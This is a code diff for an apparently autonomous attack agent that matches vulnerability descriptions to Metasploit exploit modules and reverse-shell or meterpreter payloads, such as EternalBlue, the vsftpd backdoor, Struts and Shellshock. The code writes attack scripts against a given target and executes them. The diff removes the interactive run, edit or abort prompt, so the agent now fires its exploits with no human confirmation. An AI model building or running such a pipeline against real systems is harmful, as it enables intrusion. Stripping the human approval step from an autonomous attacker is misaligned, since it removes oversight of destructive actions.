@@ -23,61 +23,23 @@ class AttackerState(BaseModel):
     next_action: Optional[str] = None
 
 class ScriptIntelligence:
-    """
-    Deterministic logic to map vulnerabilities to attack scripts.
-    Acts as the 'Brain' for the Script Generator.
-    """
+    """Deterministic logic to map vulnerabilities to attack scripts."""
     
-    # Signature Database: (Regex Pattern -> Metasploit Module Config)
     SIGNATURES = {
-        r"vsftpd\s+2\.3\.4": {
-            "module": "exploit/unix/ftp/vsftpd_234_backdoor",
-            "payload": "cmd/unix/interact",
-            "port": 21
-        },
-        r"distcc.*v1": {
-            "module": "exploit/unix/misc/distcc_exec",
-            "payload": "cmd/unix/reverse",
-            "port": 3632
-        },
-        r"samba.*3\.0\.20": {
-            "module": "exploit/multi/samba/usermap_script",
-            "payload": "cmd/unix/reverse_netcat",
-            "port": 139
-        },
-        r"ms17-010|eternalblue": {
-            "module": "exploit/windows/smb/ms17_010_eternalblue",
-            "payload": "windows/x64/meterpreter/reverse_tcp",
-            "port": 445
-        },
-        r"apache.*struts": {
-            "module": "exploit/multi/http/struts2_content_type_ognl",
-            "payload": "java/meterpreter/reverse_tcp",
-            "port": 80
-        },
-        r"shellshock|bash.*env": {
-            "module": "exploit/multi/http/apache_mod_cgi_bash_env_exec",
-            "payload": "linux/x86/meterpreter/reverse_tcp",
-            "port": 80
-        },
-        r"java.*rmi": {
-            "module": "exploit/multi/misc/java_rmi_server",
-            "payload": "java/meterpreter/reverse_tcp",
-            "port": 1099
-        },
-        r"unreal.*ircd": {
-            "module": "exploit/unix/irc/unreal_ircd_3281_backdoor",
-            "payload": "cmd/unix/reverse",
-            "port": 6667
-        }
+        r"vsftpd\s+2\.3\.4": {"module": "exploit/unix/ftp/vsftpd_234_backdoor", "payload": "cmd/unix/interact", "port": 21},
+        r"distcc.*v1": {"module": "exploit/unix/misc/distcc_exec", "payload": "cmd/unix/reverse", "port": 3632},
+        r"samba.*3\.0\.20": {"module": "exploit/multi/samba/usermap_script", "payload": "cmd/unix/reverse_netcat", "port": 139},
+        r"ms17-010|eternalblue": {"module": "exploit/windows/smb/ms17_010_eternalblue", "payload": "windows/x64/meterpreter/reverse_tcp", "port": 445},
+        r"apache.*struts": {"module": "exploit/multi/http/struts2_content_type_ognl", "payload": "java/meterpreter/reverse_tcp", "port": 80},
+        r"shellshock|bash.*env": {"module": "exploit/multi/http/apache_mod_cgi_bash_env_exec", "payload": "linux/x86/meterpreter/reverse_tcp", "port": 80},
+        r"java.*rmi": {"module": "exploit/multi/misc/java_rmi_server", "payload": "java/meterpreter/reverse_tcp", "port": 1099},
+        r"unreal.*ircd": {"module": "exploit/unix/irc/unreal_ircd_3281_backdoor", "payload": "cmd/unix/reverse", "port": 6667}
     }
 
     @classmethod
     def analyze(cls, vulnerabilities: List[Dict[str, Any]]) -> Optional[Dict[str, Any]]:
-        """Scans vulnerabilities against the signature database."""
         for vuln in vulnerabilities:
             search_text = f"{vuln.get('description', '')} {vuln.get('name', '')} {vuln.get('cve_id', '')}".lower()
-            
             for pattern, config in cls.SIGNATURES.items():
                 if re.search(pattern, search_text, re.IGNORECASE):
                     return {
@@ -89,59 +51,29 @@ class ScriptIntelligence:
                     }
         return None
 
-async def attacker_agent(target: str, vulnerabilities: List[Dict[str, Any]], learning_system: Optional[Any] = None) -> Dict[str, Any]:
-    """
-    Script Generator Agent Workflow:
-    1. Analyze (ScriptIntelligence) -> Select Exploit
-    2. Generate -> Build Python script file
-    3. Execute -> Interactive Terminal (Run/Edit/Abort) -> Subprocess
-    """
+class AttackToolchain:
+    """Helper class for GUI and Agent to share logic."""
     
-    async def analyze_node(state: AttackerState):
-        logger.info("Script Generator: Analyzing vulnerabilities...")
-        
-        if not state.vulnerabilities:
-            return {"log": ["No vulnerabilities to exploit"], "next_action": "done"}
-            
-        plan = ScriptIntelligence.analyze(state.vulnerabilities)
-        
-        if not plan:
-            logger.warning("Script Generator: No matching signatures found.")
-            return {"log": ["No automated exploit match found."], "next_action": "done"}
-            
-        return {
-            "exploit_plan": plan,
-            "log": [f"Selected strategy: {plan.get('module')}"],
-            "next_action": "generate"
-        }
-
-    async def generate_node(state: AttackerState):
-        logger.info("Script Generator: Building attack script...")
-        plan = state.exploit_plan
-        
+    @staticmethod
+    def generate_script(target: str, plan: Dict[str, Any]) -> str:
         script_dir = "generated_attacks"
         os.makedirs(script_dir, exist_ok=True)
-        
         timestamp = os.urandom(4).hex()
         filename = f"attack_{plan.get('cve_id', 'unknown').replace('-', '_')}_{timestamp}.py"
         filepath = os.path.join(script_dir, filename)
         
-        # Inject configuration directly into the script
         script_content = f"""#!/usr/bin/env python3
 import sys
 import time
 import json
 from pymetasploit3.msfrpc import MsfRpcClient
 
-# ==========================================
 # AUTO-GENERATED ATTACK SCRIPT
-# Target: {state.target}
+# Target: {target}
 # Module: {plan.get('module')}
-# ==========================================
 
 def run_attack():
-    print(f"[*] Initializing attack sequence against {state.target}...")
-    
+    print(f"[*] Initializing attack sequence against {target}...")
     try:
         client = MsfRpcClient(
             '{settings.msf_password.get_secret_value()}',
@@ -163,10 +95,7 @@ def run_attack():
         print(f"[-] Failed to load module: {{e}}")
         sys.exit(1)
     
-    # --- CONFIGURATION ---
-    exploit['RHOSTS'] = '{state.target}'
-    
-    # Injected Options
+    exploit['RHOSTS'] = '{target}'
     options = {json.dumps(plan.get('options', {}))}
     for k, v in options.items():
         if k in exploit.options:
@@ -195,106 +124,84 @@ def run_attack():
 if __name__ == "__main__":
     run_attack()
 """
+        with open(filepath, "w") as f:
+            f.write(script_content)
+        os.chmod(filepath, 0o755)
+        return filepath
+
+    @staticmethod
+    async def execute_script(script_path: str) -> Dict[str, Any]:
+        if not os.path.exists(script_path):
+            return {"error": "Script not found"}
+            
+        process = await asyncio.create_subprocess_exec(
+            sys.executable, script_path,
+            stdout=asyncio.subprocess.PIPE,
+            stderr=asyncio.subprocess.PIPE
+        )
+        stdout, stderr = await process.communicate()
+        output = stdout.decode()
+        
+        result = {}
+        success = False
+        for line in output.splitlines():
+            if line.startswith("JSON_RESULT:"):
+                try:
+                    result = json.loads(line[12:])
+                    if "job_id" in result: success = True
+                except: pass
+        
+        return {
+            "success": success,
+            "output": output,
+            "error": stderr.decode(),
+            "result": result
+        }
+
+async def attacker_agent(target: str, vulnerabilities: List[Dict[str, Any]], learning_system: Optional[Any] = None) -> Dict[str, Any]:
+    """Autonomous Agent Workflow using the Toolchain."""
+    
+    async def analyze_node(state: AttackerState):
+        plan = ScriptIntelligence.analyze(state.vulnerabilities)
+        if not plan: return {"log": ["No match"], "next_action": "done"}
+        return {"exploit_plan": plan, "next_action": "generate"}
+
+    async def generate_node(state: AttackerState):
         try:
-            with open(filepath, "w") as f:
-                f.write(script_content)
-            os.chmod(filepath, 0o755)
-            return {
-                "script_path": filepath,
-                "log": [f"Generated attack script: {filepath}"],
-                "next_action": "execute"
-            }
+            path = AttackToolchain.generate_script(state.target, state.exploit_plan)
+            return {"script_path": path, "next_action": "execute"}
         except Exception as e:
-            logger.error(f"Script generation failed: {e}")
-            return {"log": [f"Script generation error: {str(e)}"], "next_action": "done"}
+            return {"log": [str(e)], "next_action": "done"}
 
     async def execute_node(state: AttackerState):
-        if not state.script_path or not os.path.exists(state.script_path):
-            return {"log": ["Script path invalid"], "next_action": "done"}
-
-        # --- INTERACTIVE TERMINAL PROMPT ---
-        print(f"\n{'='*60}")
-        print(f"SCRIPT GENERATOR: Attack Ready")
-        print(f"Script: {state.script_path}")
-        print(f"Target: {state.target}")
-        print(f"Module: {state.exploit_plan.get('module')}")
-        print(f"{'='*60}")
+        # In autonomous mode, we skip the GUI interaction and run directly
+        res = await AttackToolchain.execute_script(state.script_path)
         
-        while True:
-            try:
-                sys.stdout.flush()
-                choice = input("\n[?] (R)un / (E)dit / (A)bort > ").lower().strip()
-                
-                if choice == 'r' or choice == '':
-                    break
-                elif choice == 'e':
-                    editor = os.environ.get('EDITOR', 'nano')
-                    subprocess.call([editor, state.script_path])
-                    print("[*] Script updated.")
-                elif choice == 'a':
-                    logger.info("Attack aborted by user.")
-                    return {"log": ["User aborted attack"], "next_action": "done"}
-            except EOFError:
-                logger.warning("Non-interactive mode detected. Auto-running.")
-                break
-
-        logger.info(f"Executing script: {state.script_path}")
-        try:
-            process = await asyncio.create_subprocess_exec(
-                sys.executable, state.script_path,
-                stdout=asyncio.subprocess.PIPE,
-                stderr=asyncio.subprocess.PIPE
-            )
-            stdout, stderr = await process.communicate()
-            output = stdout.decode()
+        if learning_system:
+            await learning_system.stream_attack_telemetry({
+                "type": "exploitation",
+                "target": state.target,
+                "success": res["success"]
+            })
             
-            print(output) # Stream output to user
-            
-            # Parse result
-            result = {}
-            success = False
-            for line in output.splitlines():
-                if line.startswith("JSON_RESULT:"):
-                    try:
-                        result = json.loads(line[12:])
-                        if "job_id" in result: success = True
-                    except: pass
+        return {
+            "exploit_result": res["result"],
+            "log": [f"Output: {res['output']}"],
+            "next_action": "done"
+        }
 
-            if learning_system:
-                await learning_system.stream_attack_telemetry({
-                    "type": "exploitation",
-                    "tool": "generated_script",
-                    "target": state.target,
-                    "success": success
-                })
-            
-            return {
-                "exploit_result": result,
-                "log": [f"Execution finished. Success: {success}"],
-                "next_action": "done"
-            }
-        except Exception as e:
-            return {"exploit_result": {"error": str(e)}, "log": [str(e)], "next_action": "done"}
-
-    # Build Graph
     workflow = StateGraph(AttackerState)
     workflow.add_node("analyze", analyze_node)
     workflow.add_node("generate", generate_node)
     workflow.add_node("execute", execute_node)
-    
     workflow.add_conditional_edges("analyze", lambda x: x.next_action, {"generate": "generate", "done": END})
     workflow.add_conditional_edges("generate", lambda x: x.next_action, {"execute": "execute", "done": END})
     workflow.add_edge("execute", END)
-    
     workflow.set_entry_point("analyze")
+    
     app = workflow.compile()
-    
-    final_state = await app.ainvoke({"target": target, "vulnerabilities": vulnerabilities})
-    
+    final = await app.ainvoke({"target": target, "vulnerabilities": vulnerabilities})
     return {
-        "success": "job_id" in (final_state.get("exploit_result") or {}),
-        "exploit_plan": final_state.get("exploit_plan"),
-        "script_path": final_state.get("script_path"),
-        "exploit_result": final_state.get("exploit_result"),
-        "log": final_state.get("log")
+        "success": "job_id" in (final.get("exploit_result") or {}),
+        "exploit_result": final.get("exploit_result")
     }
